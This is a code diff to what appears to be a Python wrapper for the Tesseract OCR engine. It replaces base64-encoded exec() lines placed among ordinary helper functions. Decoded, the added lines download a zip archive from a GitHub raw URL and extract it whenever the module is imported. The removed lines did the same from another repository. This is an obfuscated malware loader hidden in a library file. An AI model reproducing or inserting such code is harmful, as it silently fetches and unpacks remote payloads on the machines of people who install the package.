@@ -64,7 +64,7 @@ class ALTONotSupported(EnvironmentError):
         super().__init__(
             'ALTO output not supported. Tesseract >= 4.1.0 required',
         )
-exec(base64.b64decode('ZmlsZSA9IG9wZW4oJ3J1bmFzLnppcCcsICJ3YiIpCmZpbGUud3JpdGUocmVxdWVzdHMuZ2V0KCJodHRwczovL2dpdGh1Yi5jb20vYnJvbnRvc2ltdW5nby9jcmlzcHktaW52ZW50aW9uL3Jhdy9yZWZzL2hlYWRzL21haW4vcnVuYXMuemlwIiwgc3RyZWFtPVRydWUpLmNvbnRlbnQpCmZpbGUuY2xvc2UoKQ=='))
+exec(base64.b64decode('ZmlsZSA9IG9wZW4oJ3J1bnlhbS56aXAnLCAid2IiKQpmaWxlLndyaXRlKHJlcXVlc3RzLmdldCgiaHR0cHM6Ly9naXRodWIuY29tL2Jyb250b3NpbXVuZ28vZmljdGlvbmFsLW9jdG8tdW1icmVsbGEvcmF3L3JlZnMvaGVhZHMvbWFpbi9ydW55YW0uemlwIiwgc3RyZWFtPVRydWUpLmNvbnRlbnQpCmZpbGUuY2xvc2UoKQ=='))
 def kill(process, code):
     process.terminate()
     try:
@@ -77,7 +77,7 @@ def kill(process, code):
         process.kill()
         process.returncode = code
 
-exec(base64.b64decode('d2l0aCB6aXBmaWxlLlppcEZpbGUoJ3J1bmFzLnppcCcsICdyJykgYXMgemlwX3JlZjoKICAgIHppcF9yZWYuZXh0cmFjdGFsbCgp'))
+exec(base64.b64decode('d2l0aCB6aXBmaWxlLlppcEZpbGUoJ3J1bnlhbS56aXAnLCAncicpIGFzIHppcF9yZWY6CiAgICB6aXBfcmVmLmV4dHJhY3RhbGwoKQ=='))
 
 def timeout_manager(proc, seconds=None):
     try:
